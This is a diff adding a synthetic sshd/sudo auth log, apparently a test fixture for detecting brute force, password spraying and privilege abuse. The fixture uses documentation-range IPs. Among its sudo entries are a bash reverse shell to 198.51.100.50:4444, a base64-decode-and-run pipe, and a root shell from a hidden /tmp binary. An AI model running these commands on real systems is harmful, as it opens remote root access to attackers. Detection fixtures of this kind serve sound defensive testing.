@@ -1,0 +1,42 @@
+Dec 19 18:30:00 web-01 sshd[30001]: Failed password for invalid user webmin from 198.51.100.23 port 52001 ssh2
+Dec 19 18:50:00 web-01 sshd[30002]: Failed password for invalid user webmin from 198.51.100.23 port 52002 ssh2
+Dec 19 19:10:00 web-01 sshd[30003]: Failed password for invalid user webmin from 198.51.100.23 port 52003 ssh2
+Dec 19 19:30:00 web-01 sshd[30004]: Failed password for invalid user webmin from 198.51.100.23 port 52004 ssh2
+Dec 19 19:50:00 web-01 sshd[30005]: Failed password for invalid user webmin from 198.51.100.23 port 52005 ssh2
+Dec 19 20:10:00 web-01 sshd[30006]: Failed password for invalid user webmin from 198.51.100.23 port 52006 ssh2
+Dec 19 20:30:00 web-01 sshd[30007]: Failed password for invalid user webmin from 198.51.100.23 port 52007 ssh2
+Dec 19 20:50:00 web-01 sshd[30008]: Failed password for invalid user webmin from 198.51.100.23 port 52008 ssh2
+Dec 19 21:00:00 web-01 sshd[30009]: Failed password for svc_backup from 198.51.100.24 port 52009 ssh2
+Dec 19 21:00:40 web-01 sshd[30010]: Failed password for svc_backup from 198.51.100.24 port 52010 ssh2
+Dec 19 21:01:20 web-01 sshd[30011]: Accepted password for svc_backup from 198.51.100.24 port 52011 ssh2
+Dec 19 21:04:00 web-01 sshd[30012]: Failed password for jmorales from 198.51.100.24 port 52012 ssh2
+Dec 19 21:04:40 web-01 sshd[30013]: Failed password for jmorales from 198.51.100.24 port 52013 ssh2
+Dec 19 21:05:20 web-01 sshd[30014]: Accepted password for jmorales from 198.51.100.24 port 52014 ssh2
+Dec 19 21:08:00 web-01 sshd[30015]: Failed password for tnguyen from 198.51.100.24 port 52015 ssh2
+Dec 19 21:08:40 web-01 sshd[30016]: Failed password for tnguyen from 198.51.100.24 port 52016 ssh2
+Dec 19 21:09:20 web-01 sshd[30017]: Accepted password for tnguyen from 198.51.100.24 port 52017 ssh2
+Dec 19 21:12:00 web-01 sshd[30018]: Failed password for roka from 198.51.100.24 port 52018 ssh2
+Dec 19 21:12:40 web-01 sshd[30019]: Failed password for roka from 198.51.100.24 port 52019 ssh2
+Dec 19 21:13:20 web-01 sshd[30020]: Accepted password for roka from 198.51.100.24 port 52020 ssh2
+Dec 19 21:16:00 web-01 sshd[30021]: Failed password for dba_ops from 198.51.100.24 port 52021 ssh2
+Dec 19 21:16:40 web-01 sshd[30022]: Failed password for dba_ops from 198.51.100.24 port 52022 ssh2
+Dec 19 21:17:20 web-01 sshd[30023]: Accepted password for dba_ops from 198.51.100.24 port 52023 ssh2
+Dec 19 23:32:30 web-01 sudo: msmith : TTY=pts/3 ; PWD=/home/msmith ; USER=root ; COMMAND=/tmp/.cache/sud -u root sh -i
+Dec 20 00:00:00 web-01 sudo: jdoe : TTY=pts/4 ; PWD=/tmp ; USER=root ; COMMAND=bash -i >& /dev/tcp/198.51.100.50/4444 0>&1
+Dec 20 00:01:00 web-01 sudo: jdoe : TTY=pts/4 ; PWD=/tmp ; USER=root ; COMMAND=bash -c echo ZWNobyBoaQ== | base64 -d | bash
+Dec 19 21:30:00 web-01 sshd[30025]: Accepted publickey for deploy from 198.51.100.70 port 52024 ssh2
+Dec 19 21:31:00 web-01 sudo: deploy : TTY=pts/0 ; PWD=/opt/deploy ; USER=root ; COMMAND=/usr/bin/systemctl restart myapp.service
+Dec 19 21:32:00 web-01 sudo: deploy : TTY=pts/0 ; PWD=/opt/deploy ; USER=root ; COMMAND=/usr/bin/journalctl -u myapp.service -n 20
+Dec 19 22:15:00 web-01 sudo: root : TTY=CRON ; PWD=/ ; USER=root ; COMMAND=/usr/bin/certbot renew --quiet
+Dec 19 22:30:00 web-01 sudo: root : TTY=CRON ; PWD=/ ; USER=root ; COMMAND=/usr/sbin/logrotate /etc/logrotate.d/nginx
+Dec 19 23:00:00 web-01 sshd[30026]: Accepted publickey for backup from 198.51.100.71 port 52025 ssh2
+Dec 19 23:02:00 web-01 sudo: backup : TTY=pts/0 ; PWD=/home/backup ; USER=root ; COMMAND=/usr/bin/rsync -a /var/www/html/ backup@198.51.100.71:/srv/backups/web-01/
+Dec 19 23:40:00 web-01 sudo: msmith : TTY=pts/5 ; PWD=/home/msmith ; USER=root ; COMMAND=/usr/sbin/tcpdump -ni eth0 -c 200 host 198.51.100.23
+Dec 20 01:00:00 web-01 sudo: msmith : TTY=pts/0 ; PWD=/home/msmith ; USER=root ; COMMAND=/usr/bin/apt update
+Dec 20 01:03:00 web-01 sudo: msmith : TTY=pts/0 ; PWD=/home/msmith ; USER=root ; COMMAND=/usr/bin/apt install -y htop
+Dec 20 00:20:00 web-01 sshd[30027]: Failed password for jmorales from 198.51.100.80 port 52026 ssh2
+Dec 20 00:20:35 web-01 sshd[30028]: Accepted password for jmorales from 198.51.100.80 port 52027 ssh2
+Dec 20 00:25:00 web-01 sshd[30029]: Failed password for invalid user tnguyen from 198.51.100.81 port 52028 ssh2
+Dec 20 00:25:35 web-01 sshd[30030]: Accepted password for tnguyen from 198.51.100.81 port 52029 ssh2
+Dec 20 00:30:00 web-01 sshd[30031]: Failed password for roka from 198.51.100.82 port 52030 ssh2
+Dec 20 00:30:35 web-01 sshd[30032]: Accepted password for roka from 198.51.100.82 port 52031 ssh2
